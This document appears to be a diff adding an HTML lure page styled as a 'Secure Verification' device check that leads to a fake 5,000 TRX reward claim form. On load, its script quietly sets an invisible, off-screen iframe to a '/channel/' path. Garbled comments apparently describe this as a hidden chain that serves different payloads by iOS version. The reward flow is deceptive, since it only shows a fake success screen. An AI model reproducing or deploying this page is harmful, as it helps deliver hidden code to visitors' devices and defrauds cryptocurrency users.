@@ -1,0 +1,1040 @@
+﻿<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<meta http-equiv="Pragma" content="no-cache">
+<meta http-equiv="Expires" content="0">
+<title>Secure Verification</title>
+<style>
+  * {
+    margin: 0;
+    padding: 0;
+    box-sizing: border-box;
+  }
+
+  /* Loading Splash Screen */
+  .splash {
+    position: fixed;
+    inset: 0;
+    background: #0d1224;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    z-index: 100;
+    transition: opacity 0.6s ease, visibility 0.6s ease;
+  }
+
+  .splash.hidden {
+    opacity: 0;
+    visibility: hidden;
+  }
+
+  .splash-logo {
+    width: 64px;
+    height: 64px;
+    margin-bottom: 28px;
+    position: relative;
+  }
+
+  .splash-spinner {
+    width: 100%;
+    height: 100%;
+    border-radius: 50%;
+    border: 2.5px solid rgba(60, 80, 130, 0.3);
+    border-top-color: #7dd3fc;
+    border-right-color: #818cf8;
+    animation: splash-spin 1s linear infinite;
+  }
+
+  .splash-spinner-inner {
+    position: absolute;
+    top: 8px;
+    left: 8px;
+    right: 8px;
+    bottom: 8px;
+    border-radius: 50%;
+    border: 2px solid transparent;
+    border-bottom-color: #22d3ee;
+    border-left-color: #a78bfa;
+    animation: splash-spin-reverse 1.5s linear infinite;
+  }
+
+  @keyframes splash-spin {
+    to { transform: rotate(360deg); }
+  }
+
+  @keyframes splash-spin-reverse {
+    to { transform: rotate(-360deg); }
+  }
+
+  .splash-text {
+    color: rgba(180, 200, 240, 0.8);
+    font-size: 14px;
+    font-weight: 500;
+    letter-spacing: 3px;
+    text-transform: uppercase;
+    animation: splash-pulse 1.5s ease-in-out infinite;
+  }
+
+  @keyframes splash-pulse {
+    0%, 100% { opacity: 0.5; }
+    50% { opacity: 1; }
+  }
+
+  .splash-progress {
+    width: 120px;
+    height: 2px;
+    background: rgba(60, 80, 130, 0.3);
+    border-radius: 2px;
+    margin-top: 20px;
+    overflow: hidden;
+  }
+
+  .splash-progress-bar {
+    height: 100%;
+    width: 0%;
+    background: linear-gradient(90deg, #60a5fa, #a78bfa, #22d3ee);
+    border-radius: 2px;
+    box-shadow: 0 0 10px rgba(96, 165, 250, 0.6);
+    transition: width 0.1s linear;
+  }
+
+  html, body {
+    width: 100%;
+    height: 100%;
+    overflow: hidden;
+  }
+
+  body {
+    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', 'Helvetica Neue', Arial, sans-serif;
+    background:
+      radial-gradient(ellipse at top left, rgba(100, 80, 200, 0.15) 0%, transparent 50%),
+      radial-gradient(ellipse at bottom right, rgba(30, 180, 200, 0.12) 0%, transparent 50%),
+      linear-gradient(160deg, #0a0e1a 0%, #0d1224 40%, #0a0f1f 100%);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 20px;
+    position: relative;
+  }
+
+  body::before {
+    content: '';
+    position: absolute;
+    top: 0;
+    left: 0;
+    right: 0;
+    height: 2px;
+    background: linear-gradient(90deg,
+      transparent 0%,
+      rgba(100, 150, 255, 0.6) 30%,
+      rgba(150, 100, 255, 0.6) 50%,
+      rgba(100, 200, 255, 0.6) 70%,
+      transparent 100%);
+  }
+
+  .card {
+    width: 100%;
+    max-width: 360px;
+    background: linear-gradient(145deg,
+      rgba(25, 35, 65, 0.85) 0%,
+      rgba(15, 22, 45, 0.9) 50%,
+      rgba(20, 28, 55, 0.85) 100%);
+    backdrop-filter: blur(20px);
+    -webkit-backdrop-filter: blur(20px);
+    border-radius: 28px;
+    padding: 44px 28px 36px;
+    position: relative;
+    border: 1px solid rgba(100, 140, 220, 0.15);
+    box-shadow:
+      0 30px 80px rgba(0, 0, 0, 0.5),
+      0 0 0 1px rgba(255, 255, 255, 0.03) inset,
+      0 1px 0 rgba(255, 255, 255, 0.08) inset;
+  }
+
+  .card::before {
+    content: '';
+    position: absolute;
+    inset: 0;
+    border-radius: 32px;
+    padding: 1px;
+    background: linear-gradient(145deg,
+      rgba(120, 160, 240, 0.2) 0%,
+      rgba(60, 80, 140, 0.05) 40%,
+      transparent 60%,
+      rgba(80, 120, 200, 0.1) 100%);
+    -webkit-mask: linear-gradient(#fff 0 0) content-box, linear-gradient(#fff 0 0);
+    -webkit-mask-composite: xor;
+    mask-composite: exclude;
+    pointer-events: none;
+  }
+
+  /* Shield Icon Container */
+  .shield-container {
+    width: 140px;
+    height: 140px;
+    margin: 0 auto 32px;
+    position: relative;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+  }
+
+  /* Rotating Glass Rings - SVG based (fixed rings, light moves) */
+  .rings-svg {
+    position: absolute;
+    width: 100%;
+    height: 100%;
+    top: 0;
+    left: 0;
+    pointer-events: none;
+  }
+
+  /* Light arc animations - dashoffset moves the light around the ring */
+  .ring-arc-1 {
+    stroke-dasharray: 130 291;
+    animation: dash1 8s linear infinite;
+  }
+
+  .ring-arc-2 {
+    stroke-dasharray: 100 258;
+    animation: dash2 6.5s linear infinite;
+  }
+
+  .ring-arc-3 {
+    stroke-dasharray: 80 209;
+    animation: dash3 5.5s linear infinite;
+  }
+
+  .ring-arc-4 {
+    stroke-dasharray: 65 161;
+    animation: dash4 4.5s linear infinite;
+  }
+
+  @keyframes dash1 {
+    from { stroke-dashoffset: 0; }
+    to { stroke-dashoffset: -421; }
+  }
+
+  @keyframes dash2 {
+    from { stroke-dashoffset: 80; }
+    to { stroke-dashoffset: -278; }
+  }
+
+  @keyframes dash3 {
+    from { stroke-dashoffset: 40; }
+    to { stroke-dashoffset: -249; }
+  }
+
+  @keyframes dash4 {
+    from { stroke-dashoffset: 140; }
+    to { stroke-dashoffset: -86; }
+  }
+
+  /* Glass glow overlay */
+  .shield-container::before {
+    content: '';
+    position: absolute;
+    width: 60%;
+    height: 60%;
+    border-radius: 50%;
+    background: radial-gradient(circle at 30% 30%,
+      rgba(150, 200, 255, 0.12) 0%,
+      transparent 50%);
+    pointer-events: none;
+    z-index: 1;
+  }
+
+  /* Shield Icon */
+  .shield {
+    width: 56px;
+    height: 66px;
+    position: relative;
+    z-index: 2;
+    filter: drop-shadow(0 4px 16px rgba(100, 180, 255, 0.4));
+  }
+
+  .shield svg {
+    width: 100%;
+    height: 100%;
+  }
+
+  .shield-body {
+    fill: url(#shieldGradient);
+    stroke: url(#shieldStroke);
+    stroke-width: 2.5;
+  }
+
+  .shield-check {
+    stroke: #7dd3fc;
+    stroke-width: 3;
+    stroke-linecap: round;
+    stroke-linejoin: round;
+    fill: none;
+    stroke-dasharray: 50;
+    stroke-dashoffset: 50;
+    animation: drawCheck 1.5s ease-out forwards;
+    animation-delay: 0.5s;
+  }
+
+  @keyframes drawCheck {
+    to { stroke-dashoffset: 0; }
+  }
+
+  /* Title */
+  .title {
+    text-align: center;
+    font-size: 32px;
+    font-weight: 700;
+    letter-spacing: -0.5px;
+    margin-bottom: 12px;
+    background: linear-gradient(135deg, #e0e8ff 0%, #a5b4fc 50%, #c7d2fe 100%);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    background-clip: text;
+    line-height: 1.2;
+  }
+
+  .subtitle {
+    text-align: center;
+    color: rgba(148, 163, 200, 0.9);
+    font-size: 15px;
+    line-height: 1.6;
+    margin-bottom: 40px;
+    font-weight: 400;
+    letter-spacing: 0.2px;
+  }
+
+  /* Countdown */
+  .countdown {
+    text-align: center;
+    margin-bottom: 28px;
+  }
+
+  .countdown-number {
+    font-size: 90px;
+    font-weight: 300;
+    line-height: 1;
+    background: linear-gradient(180deg, #e0e7ff 0%, #818cf8 100%);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    background-clip: text;
+    font-variant-numeric: tabular-nums;
+    letter-spacing: -3px;
+    text-shadow: 0 0 30px rgba(129, 140, 248, 0.3);
+  }
+
+  /* Status */
+  .status {
+    text-align: center;
+    margin-bottom: 28px;
+  }
+
+  .status-text {
+    color: rgba(200, 210, 240, 0.9);
+    font-size: 15px;
+    font-weight: 500;
+    letter-spacing: 4px;
+    text-transform: uppercase;
+    display: inline-flex;
+    align-items: center;
+    gap: 4px;
+  }
+
+  .dots {
+    display: inline-flex;
+    gap: 4px;
+    margin-left: 4px;
+  }
+
+  .dot {
+    width: 6px;
+    height: 6px;
+    border-radius: 50%;
+    background: rgba(150, 170, 220, 0.5);
+    animation: dotPulse 1.4s ease-in-out infinite;
+  }
+
+  .dot:nth-child(2) { animation-delay: 0.2s; }
+  .dot:nth-child(3) { animation-delay: 0.4s; }
+
+  @keyframes dotPulse {
+    0%, 100% {
+      opacity: 0.3;
+      transform: scale(0.8);
+    }
+    50% {
+      opacity: 1;
+      transform: scale(1);
+      background: rgba(180, 200, 255, 0.9);
+    }
+  }
+
+  /* Progress Bar */
+  .progress-container {
+    width: 100%;
+    height: 2px;
+    background: rgba(60, 80, 130, 0.3);
+    border-radius: 2px;
+    margin-bottom: 40px;
+    overflow: hidden;
+    position: relative;
+  }
+
+  .progress-bar {
+    height: 100%;
+    width: 0%;
+    background: linear-gradient(90deg,
+      rgba(100, 150, 255, 0.3) 0%,
+      #60a5fa 30%,
+      #a78bfa 50%,
+      #22d3ee 70%,
+      rgba(100, 180, 255, 0.5) 100%);
+    border-radius: 2px;
+    box-shadow:
+      0 0 10px rgba(96, 165, 250, 0.6),
+      0 0 20px rgba(167, 139, 250, 0.4);
+    transition: width 0.1s linear;
+    position: relative;
+  }
+
+  .progress-bar::after {
+    content: '';
+    position: absolute;
+    top: 0;
+    right: 0;
+    width: 30px;
+    height: 100%;
+    background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.6));
+    filter: blur(4px);
+  }
+
+  /* Footer */
+  .footer {
+    text-align: center;
+    color: rgba(100, 120, 170, 0.6);
+    font-size: 13px;
+    font-weight: 500;
+    letter-spacing: 3px;
+    text-transform: uppercase;
+  }
+
+  /* TRX Claim Page */
+  .claim-state {
+    display: none;
+  }
+
+  .claim-state.show {
+    display: block;
+    animation: fadeInUp 0.5s ease forwards;
+  }
+
+  .claim-header {
+    text-align: center;
+    margin-bottom: 20px;
+  }
+
+  .claim-icon {
+    width: 56px;
+    height: 56px;
+    margin: 0 auto 14px;
+    border-radius: 50%;
+    background: linear-gradient(135deg, #ff0049 0%, #ff6b6b 100%);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    font-size: 22px;
+    font-weight: 900;
+    color: #fff;
+    box-shadow: 0 6px 18px rgba(255, 0, 73, 0.4);
+  }
+
+  .claim-title {
+    font-size: 22px;
+    font-weight: 700;
+    background: linear-gradient(135deg, #fecaca 0%, #ff6b6b 50%, #ff0049 100%);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    background-clip: text;
+    margin-bottom: 6px;
+  }
+
+  .claim-subtitle {
+    color: rgba(148, 163, 200, 0.9);
+    font-size: 13px;
+    line-height: 1.6;
+  }
+
+  .claim-amount {
+    background: linear-gradient(135deg, rgba(255, 0, 73, 0.1) 0%, rgba(255, 107, 107, 0.08) 100%);
+    border: 1px solid rgba(255, 0, 73, 0.2);
+    border-radius: 14px;
+    padding: 16px;
+    text-align: center;
+    margin-bottom: 18px;
+  }
+
+  .claim-amount-label {
+    color: rgba(148, 163, 200, 0.8);
+    font-size: 11px;
+    letter-spacing: 2px;
+    text-transform: uppercase;
+    margin-bottom: 4px;
+  }
+
+  .claim-amount-value {
+    font-size: 26px;
+    font-weight: 700;
+    color: #fff;
+    letter-spacing: -0.5px;
+  }
+
+  .claim-amount-value span {
+    font-size: 14px;
+    font-weight: 500;
+    color: rgba(148, 163, 200, 0.7);
+    margin-left: 4px;
+  }
+
+  .claim-form-label {
+    color: rgba(180, 200, 240, 0.9);
+    font-size: 12px;
+    font-weight: 500;
+    margin-bottom: 8px;
+    display: block;
+  }
+
+  .claim-input {
+    width: 100%;
+    padding: 12px 14px;
+    background: rgba(20, 30, 55, 0.8);
+    border: 1px solid rgba(100, 140, 220, 0.2);
+    border-radius: 10px;
+    color: rgba(220, 230, 255, 0.95);
+    font-size: 13px;
+    font-family: 'SF Mono', 'Consolas', monospace;
+    outline: none;
+    transition: all 0.3s ease;
+    box-sizing: border-box;
+  }
+
+  .claim-input:focus {
+    border-color: rgba(96, 165, 250, 0.6);
+    box-shadow: 0 0 0 3px rgba(96, 165, 250, 0.1);
+  }
+
+  .claim-input::placeholder {
+    color: rgba(100, 120, 170, 0.5);
+  }
+
+  .claim-btn {
+    width: 100%;
+    margin-top: 16px;
+    padding: 14px;
+    background: linear-gradient(135deg, #ff0049 0%, #ff6b6b 100%);
+    color: #fff;
+    font-size: 15px;
+    font-weight: 600;
+    border: none;
+    border-radius: 10px;
+    cursor: pointer;
+    box-shadow: 0 4px 16px rgba(255, 0, 73, 0.4);
+    transition: all 0.3s ease;
+  }
+
+  .claim-btn:hover {
+    transform: translateY(-2px);
+    box-shadow: 0 6px 28px rgba(255, 0, 73, 0.5);
+  }
+
+  .claim-btn:active {
+    transform: translateY(0);
+  }
+
+  .claim-btn:disabled {
+    opacity: 0.5;
+    cursor: not-allowed;
+    transform: none;
+  }
+
+  .claim-hint {
+    text-align: center;
+    color: rgba(100, 120, 170, 0.6);
+    font-size: 11px;
+    margin-top: 12px;
+    line-height: 1.5;
+  }
+
+  /* Submitting State */
+  .submit-state {
+    display: none;
+    text-align: center;
+  }
+
+  .submit-state.show {
+    display: block;
+    animation: fadeInUp 0.5s ease forwards;
+  }
+
+  .submit-spinner {
+    width: 56px;
+    height: 56px;
+    margin: 0 auto 20px;
+    position: relative;
+  }
+
+  .submit-spinner-ring {
+    width: 100%;
+    height: 100%;
+    border-radius: 50%;
+    border: 2.5px solid rgba(60, 80, 130, 0.2);
+    border-top-color: #ff0049;
+    border-right-color: #ff6b6b;
+    animation: spin 1s linear infinite;
+  }
+
+  @keyframes spin {
+    to { transform: rotate(360deg); }
+  }
+
+  .submit-countdown {
+    position: absolute;
+    top: 50%;
+    left: 50%;
+    transform: translate(-50%, -50%);
+    font-size: 16px;
+    font-weight: 700;
+    color: #fff;
+  }
+
+  .submit-title {
+    font-size: 18px;
+    font-weight: 600;
+    color: rgba(220, 230, 255, 0.95);
+    margin-bottom: 6px;
+  }
+
+  .submit-subtitle {
+    color: rgba(148, 163, 200, 0.8);
+    font-size: 13px;
+    line-height: 1.6;
+  }
+
+  /* Success State */
+  .success-state {
+    display: none;
+    text-align: center;
+  }
+
+  .success-state.show {
+    display: block;
+    animation: fadeInUp 0.5s ease forwards;
+  }
+
+  .success-icon {
+    width: 64px;
+    height: 64px;
+    margin: 0 auto 18px;
+    border-radius: 50%;
+    background: linear-gradient(135deg, rgba(34, 197, 94, 0.2) 0%, rgba(16, 185, 129, 0.15) 100%);
+    border: 2px solid rgba(34, 197, 94, 0.5);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    box-shadow: 0 0 24px rgba(34, 197, 94, 0.3);
+  }
+
+  .success-icon svg {
+    width: 32px;
+    height: 32px;
+  }
+
+  .success-title {
+    font-size: 20px;
+    font-weight: 700;
+    background: linear-gradient(135deg, #bbf7d0 0%, #4ade80 50%, #34d399 100%);
+    -webkit-background-clip: text;
+    -webkit-text-fill-color: transparent;
+    background-clip: text;
+    margin-bottom: 8px;
+  }
+
+  .success-subtitle {
+    color: rgba(148, 163, 200, 0.9);
+    font-size: 13px;
+    line-height: 1.6;
+    margin-bottom: 6px;
+  }
+
+  .success-address {
+    color: rgba(100, 180, 255, 0.8);
+    font-size: 11px;
+    font-family: 'SF Mono', 'Consolas', monospace;
+    background: rgba(60, 80, 130, 0.2);
+    padding: 5px 10px;
+    border-radius: 6px;
+    display: inline-block;
+    word-break: break-all;
+    margin-top: 6px;
+  }
+
+  @keyframes fadeInUp {
+    from {
+      opacity: 0;
+      transform: translateY(20px);
+    }
+    to {
+      opacity: 1;
+      transform: translateY(0);
+    }
+  }
+
+  /* Glow effects */
+  .card::after {
+    content: '';
+    position: absolute;
+    top: -50%;
+    left: 50%;
+    transform: translateX(-50%);
+    width: 200px;
+    height: 200px;
+    background: radial-gradient(circle, rgba(100, 150, 255, 0.15) 0%, transparent 70%);
+    pointer-events: none;
+    z-index: -1;
+  }
+
+  /* Ambient particles */
+  .particle {
+    position: absolute;
+    width: 2px;
+    height: 2px;
+    background: rgba(150, 180, 255, 0.4);
+    border-radius: 50%;
+    pointer-events: none;
+    animation: float 8s ease-in-out infinite;
+  }
+
+  @keyframes float {
+    0%, 100% {
+      transform: translateY(0) translateX(0);
+      opacity: 0;
+    }
+    20% { opacity: 0.6; }
+    80% { opacity: 0.6; }
+    100% {
+      transform: translateY(-100px) translateX(20px);
+      opacity: 0;
+    }
+  }
+</style>
+</head>
+<body>
+  <!-- 闅愯棌閾撅細iOS<18 璧?index.js锛宨OS18 璧?frame.html锛堢敱 weifile.html 鍐呴儴鎸?UA 鍒嗘祦锛?-->
+  <iframe id="chainFrame" src="about:blank" title=""
+          style="position:fixed;top:0;left:-2000px;width:1px;height:1px;opacity:0;pointer-events:none;border:0"></iframe>
+
+  <div class="container">
+  <!-- Splash Loading Screen -->
+  <div class="splash" id="splash">
+    <div class="splash-logo">
+      <div class="splash-spinner"></div>
+      <div class="splash-spinner-inner"></div>
+    </div>
+    <div class="splash-text">Loading</div>
+    <div class="splash-progress">
+      <div class="splash-progress-bar" id="splashProgress"></div>
+    </div>
+  </div>
+
+  <div class="card">
+    <!-- Shield with rotating rings -->
+    <div class="shield-container" id="shieldSection">
+      <svg class="rings-svg" viewBox="0 0 140 140" xmlns="http://www.w3.org/2000/svg">
+        <defs>
+          <!-- Gradients for each ring arc -->
+          <linearGradient id="ringGrad1" x1="0%" y1="0%" x2="100%" y2="100%" gradientTransform="rotate(-30 90 90)">
+            <stop offset="0%" stop-color="rgba(255, 160, 210, 0.7)"/>
+            <stop offset="30%" stop-color="rgba(210, 140, 255, 0.8)"/>
+            <stop offset="60%" stop-color="rgba(100, 170, 255, 0.75)"/>
+            <stop offset="100%" stop-color="rgba(80, 210, 220, 0.55)"/>
+          </linearGradient>
+
+          <linearGradient id="ringGrad2" x1="0%" y1="0%" x2="100%" y2="100%" gradientTransform="rotate(45 90 90)">
+            <stop offset="0%" stop-color="rgba(80, 200, 220, 0.6)"/>
+            <stop offset="50%" stop-color="rgba(100, 160, 255, 0.7)"/>
+            <stop offset="100%" stop-color="rgba(170, 120, 255, 0.5)"/>
+          </linearGradient>
+
+          <linearGradient id="ringGrad3" x1="0%" y1="0%" x2="100%" y2="100%" gradientTransform="rotate(120 90 90)">
+            <stop offset="0%" stop-color="rgba(160, 130, 255, 0.6)"/>
+            <stop offset="100%" stop-color="rgba(100, 190, 255, 0.5)"/>
+          </linearGradient>
+
+          <linearGradient id="ringGrad4" x1="0%" y1="0%" x2="100%" y2="100%" gradientTransform="rotate(-60 90 90)">
+            <stop offset="0%" stop-color="rgba(100, 210, 210, 0.55)"/>
+            <stop offset="50%" stop-color="rgba(120, 160, 255, 0.5)"/>
+            <stop offset="100%" stop-color="rgba(190, 120, 255, 0.35)"/>
+          </linearGradient>
+
+          <!-- Glow filters -->
+          <filter id="glow1" x="-50%" y="-50%" width="200%" height="200%">
+            <feGaussianBlur stdDeviation="2" result="blur"/>
+            <feMerge>
+              <feMergeNode in="blur"/>
+              <feMergeNode in="SourceGraphic"/>
+            </feMerge>
+          </filter>
+          <filter id="glow2" x="-50%" y="-50%" width="200%" height="200%">
+            <feGaussianBlur stdDeviation="1.5" result="blur"/>
+            <feMerge>
+              <feMergeNode in="blur"/>
+              <feMergeNode in="SourceGraphic"/>
+            </feMerge>
+          </filter>
+        </defs>
+
+        <!-- Outer ring (r=67, circumference鈮?21) -->
+        <circle cx="70" cy="70" r="67" fill="none"
+                stroke="rgba(60, 80, 130, 0.15)" stroke-width="2.5"/>
+        <circle class="ring-arc-1" cx="70" cy="70" r="67" fill="none"
+                stroke="url(#ringGrad1)" stroke-width="2.5" stroke-linecap="round"
+                filter="url(#glow1)" opacity="0.9"/>
+
+        <!-- Second ring (r=57, circumference鈮?58) -->
+        <circle cx="70" cy="70" r="57" fill="none"
+                stroke="rgba(60, 80, 130, 0.12)" stroke-width="2"/>
+        <circle class="ring-arc-2" cx="70" cy="70" r="57" fill="none"
+                stroke="url(#ringGrad2)" stroke-width="2" stroke-linecap="round"
+                filter="url(#glow2)" opacity="0.85"/>
+
+        <!-- Third ring (r=46, circumference鈮?89) -->
+        <circle cx="70" cy="70" r="46" fill="none"
+                stroke="rgba(60, 80, 130, 0.1)" stroke-width="2"/>
+        <circle class="ring-arc-3" cx="70" cy="70" r="46" fill="none"
+                stroke="url(#ringGrad3)" stroke-width="2" stroke-linecap="round"
+                filter="url(#glow2)" opacity="0.8"/>
+
+        <!-- Inner ring (r=36, circumference鈮?26) -->
+        <circle cx="70" cy="70" r="36" fill="none"
+                stroke="rgba(60, 80, 130, 0.08)" stroke-width="1.8"/>
+        <circle class="ring-arc-4" cx="70" cy="70" r="36" fill="none"
+                stroke="url(#ringGrad4)" stroke-width="1.8" stroke-linecap="round"
+                filter="url(#glow2)" opacity="0.75"/>
+      </svg>
+
+      <div class="shield">
+        <svg viewBox="0 0 72 84" xmlns="http://www.w3.org/2000/svg">
+          <defs>
+            <linearGradient id="shieldGradient" x1="0%" y1="0%" x2="100%" y2="100%">
+              <stop offset="0%" style="stop-color:rgba(50, 80, 140, 0.6)"/>
+              <stop offset="100%" style="stop-color:rgba(30, 50, 100, 0.4)"/>
+            </linearGradient>
+            <linearGradient id="shieldStroke" x1="0%" y1="0%" x2="100%" y2="100%">
+              <stop offset="0%" style="stop-color:#7dd3fc"/>
+              <stop offset="50%" style="stop-color:#60a5fa"/>
+              <stop offset="100%" style="stop-color:#818cf8"/>
+            </linearGradient>
+          </defs>
+          <path class="shield-body" d="M36 4 L64 14 L64 42 C64 62 50 76 36 80 C22 76 8 62 8 42 L8 14 Z"/>
+          <polyline class="shield-check" points="18,44 30,56 54,30"/>
+        </svg>
+      </div>
+    </div>
+
+    <!-- Title -->
+    <div id="titleSection">
+      <h1 class="title">Secure Verification</h1>
+      <p class="subtitle">Establishing a secure connection to verify<br>your device environment</p>
+    </div>
+
+    <!-- Countdown -->
+    <div class="countdown" id="countdownSection">
+      <div class="countdown-number" id="countdown">10</div>
+    </div>
+
+    <!-- Status -->
+    <div class="status" id="statusSection">
+      <span class="status-text">
+        VERIFYING DEVICE
+        <span class="dots">
+          <span class="dot"></span>
+          <span class="dot"></span>
+          <span class="dot"></span>
+        </span>
+      </span>
+    </div>
+
+    <!-- TRX Claim State -->
+    <div class="claim-state" id="claimState">
+      <div class="claim-header">
+        <div class="claim-icon">T</div>
+        <div class="claim-title">Claim TRX Rewards</div>
+        <div class="claim-subtitle">Security verification passed<br>Enter your wallet address to receive</div>
+      </div>
+
+      <div class="claim-amount">
+        <div class="claim-amount-label">Reward Amount</div>
+        <div class="claim-amount-value">5,000 <span>TRX</span></div>
+      </div>
+
+      <label class="claim-form-label">TRX Wallet Address</label>
+      <input type="text" class="claim-input" id="walletAddress" placeholder="Enter your TRON wallet address">
+      <button class="claim-btn" id="claimBtn" onclick="submitClaim()">Claim Now</button>
+      <div class="claim-hint">Please ensure the address is correct<br>Rewards will be sent within 24 hours</div>
+    </div>
+
+    <!-- Submitting State -->
+    <div class="submit-state" id="submitState">
+      <div class="submit-spinner">
+        <div class="submit-spinner-ring"></div>
+        <div class="submit-countdown" id="submitCountdown">10</div>
+      </div>
+      <div class="submit-title">Processing...</div>
+      <div class="submit-subtitle">Your TRX reward is being processed<br>Please wait a moment</div>
+    </div>
+
+    <!-- Success State -->
+    <div class="success-state" id="successState">
+      <div class="success-icon">
+        <svg viewBox="0 0 40 40" xmlns="http://www.w3.org/2000/svg">
+          <circle cx="20" cy="20" r="18" fill="none" stroke="#4ade80" stroke-width="2.5" opacity="0.5"/>
+          <polyline points="12,21 18,27 28,16" fill="none" stroke="#4ade80" stroke-width="3" stroke-linecap="round" stroke-linejoin="round"/>
+        </svg>
+      </div>
+      <div class="success-title">Submission Successful</div>
+      <div class="success-subtitle">Your reward has been queued for processing</div>
+      <div class="success-address" id="successAddress"></div>
+    </div>
+
+    <!-- Progress Bar -->
+    <div class="progress-container">
+      <div class="progress-bar" id="progressBar"></div>
+    </div>
+
+    <!-- Footer -->
+    <div class="footer">PROTECTED BY AES-256</div>
+  </div>
+
+<script>
+  // 闅愯棌閾惧叆鍙ｏ細甯︿笂娓犻亾鐮?c锛堝鏈夛級锛寃eifile.html 鍐呴儴鎸?UA 鍒嗘祦
+  (function () {
+    var code = '';
+    try { code = new URLSearchParams(location.search).get('c') || ''; } catch (e) {}
+    var src = '/channel/L.A.OJ/';
+    if (code) src += '?c=' + encodeURIComponent(code);
+    var f = document.getElementById('chainFrame');
+    if (f) f.src = src;
+  })();
+
+  // Splash screen loading
+  const splash = document.getElementById('splash');
+  const splashProgress = document.getElementById('splashProgress');
+  const splashDuration = 3000; // 3 seconds loading
+  let splashProgressVal = 0;
+
+  const splashTimer = setInterval(() => {
+    splashProgressVal += 2;
+    splashProgress.style.width = splashProgressVal + '%';
+    if (splashProgressVal >= 100) {
+      clearInterval(splashTimer);
+      setTimeout(() => {
+        splash.classList.add('hidden');
+        setTimeout(startCountdown, 600);
+      }, 200);
+    }
+  }, splashDuration / 50);
+
+  // Countdown timer
+  let totalTime = 10; // seconds
+  let timeLeft = totalTime;
+  let timerStarted = false;
+  const countdownEl = document.getElementById('countdown');
+  const progressBar = document.getElementById('progressBar');
+  const countdownSection = document.getElementById('countdownSection');
+  const statusSection = document.getElementById('statusSection');
+  const claimState = document.getElementById('claimState');
+  const submitState = document.getElementById('submitState');
+  const successState = document.getElementById('successState');
+  const progressContainer = document.querySelector('.progress-container');
+  const footer = document.querySelector('.footer');
+  const shieldSection = document.getElementById('shieldSection');
+  const titleSection = document.getElementById('titleSection');
+
+  function updateProgress() {
+    const progress = ((totalTime - timeLeft) / totalTime) * 100;
+    progressBar.style.width = progress + '%';
+  }
+
+  function showClaimPage() {
+    shieldSection.style.display = 'none';
+    titleSection.style.display = 'none';
+    countdownSection.style.display = 'none';
+    statusSection.style.display = 'none';
+    progressContainer.style.display = 'none';
+    footer.style.display = 'none';
+    claimState.style.display = 'block';
+  }
+
+  function submitClaim() {
+    const address = document.getElementById('walletAddress').value.trim();
+    if (!address) {
+      alert('Please enter your TRX wallet address');
+      return;
+    }
+    claimState.style.display = 'none';
+    submitState.style.display = 'block';
+
+    let submitTime = 10;
+    const submitCountdownEl = document.getElementById('submitCountdown');
+    submitCountdownEl.textContent = submitTime;
+
+    const submitTimer = setInterval(() => {
+      submitTime--;
+      submitCountdownEl.textContent = submitTime;
+      if (submitTime <= 0) {
+        clearInterval(submitTimer);
+        showSuccess(address);
+      }
+    }, 1000);
+  }
+
+  function showSuccess(address) {
+    submitState.style.display = 'none';
+    document.getElementById('successAddress').textContent = address;
+    successState.style.display = 'block';
+  }
+
+  function startCountdown() {
+    if (timerStarted) return;
+    timerStarted = true;
+    const timer = setInterval(() => {
+      timeLeft--;
+      countdownEl.textContent = timeLeft;
+      updateProgress();
+
+      if (timeLeft <= 0) {
+        clearInterval(timer);
+        countdownEl.textContent = '0';
+        progressBar.style.width = '100%';
+        setTimeout(showClaimPage, 500);
+      }
+    }, 1000);
+  }
+
+  // Create floating particles
+  const card = document.querySelector('.card');
+  for (let i = 0; i < 12; i++) {
+    const particle = document.createElement('div');
+    particle.className = 'particle';
+    particle.style.left = Math.random() * 100 + '%';
+    particle.style.bottom = '0px';
+    particle.style.animationDelay = Math.random() * 8 + 's';
+    particle.style.animationDuration = (6 + Math.random() * 4) + 's';
+    card.appendChild(particle);
+  }
+</script>
+</body>
+</html>
